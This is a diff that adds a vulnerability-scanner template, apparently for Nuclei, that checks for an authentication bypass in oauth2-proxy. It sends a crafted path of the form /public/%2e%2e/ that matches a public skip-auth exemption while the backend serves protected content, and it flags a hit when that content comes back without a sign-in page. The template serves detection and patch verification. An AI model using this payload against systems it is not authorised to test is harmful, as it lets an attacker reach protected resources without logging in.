@@ -1,0 +1,67 @@
+id: ghsa-63jm-59jj-478j
+
+info:
+  name: oauth2-proxy - Authentication Bypass via Inconsistent skip-auth Path Interpretation
+  author: oneday
+  severity: critical
+  description: |
+    oauth2-proxy before v7.15.5 evaluates --skip-auth-regex / --skip-auth-route
+    exemptions against a decoded request path (url.Parse) that is interpreted
+    differently by the component that finally routes the request. A path such as
+    /public/%2e%2e/ matches a public-route exemption (^/public) while the
+    downstream server resolves the dot segments and serves the protected
+    resource at /.  This template sends a baseline request to the protected
+    path (expected to require authentication) and then the same resource
+    reached through the crafted public-prefixed path. A match means the
+    unauthenticated crafted request returned the protected content.
+
+    Tune the variables for the deployment under test: public_prefix is the
+    exempted public path prefix, protected_path is the protected resource to
+    reach, and marker is a string that only appears in the protected content.
+  reference:
+    - https://github.com/oauth2-proxy/oauth2-proxy/security/advisories/GHSA-63jm-59jj-478j
+    - https://github.com/oauth2-proxy/oauth2-proxy/releases/tag/v7.15.5
+  classification:
+    cve-id: CVE-2026-162896
+    cwe-id:
+      - CWE-180
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N
+    cvss-score: 9.1
+  metadata:
+    vendor: oauth2-proxy
+    product: oauth2-proxy
+    verified: true
+  tags: cve,cve2026,oneday,auth-bypass,oauth2-proxy,skip-auth,path-traversal
+
+variables:
+  public_prefix: "public"
+  protected_path: "/"
+  marker: "Welcome to nginx!"
+
+http:
+  - raw:
+      - |
+        GET {{protected_path}} HTTP/1.1
+        Host: {{Hostname}}
+
+      - |
+        GET /{{public_prefix}}/%2e%2e{{protected_path}} HTTP/1.1
+        Host: {{Hostname}}
+
+    req-condition: true
+    matchers-condition: and
+    matchers:
+      - type: dsl
+        dsl:
+          - "status_code_1 != 200 && status_code_2 == 200"
+
+      - type: word
+        part: body_2
+        words:
+          - "{{marker}}"
+
+      - type: word
+        part: body_2
+        words:
+          - "<title>Sign In</title>"
+        negative: true
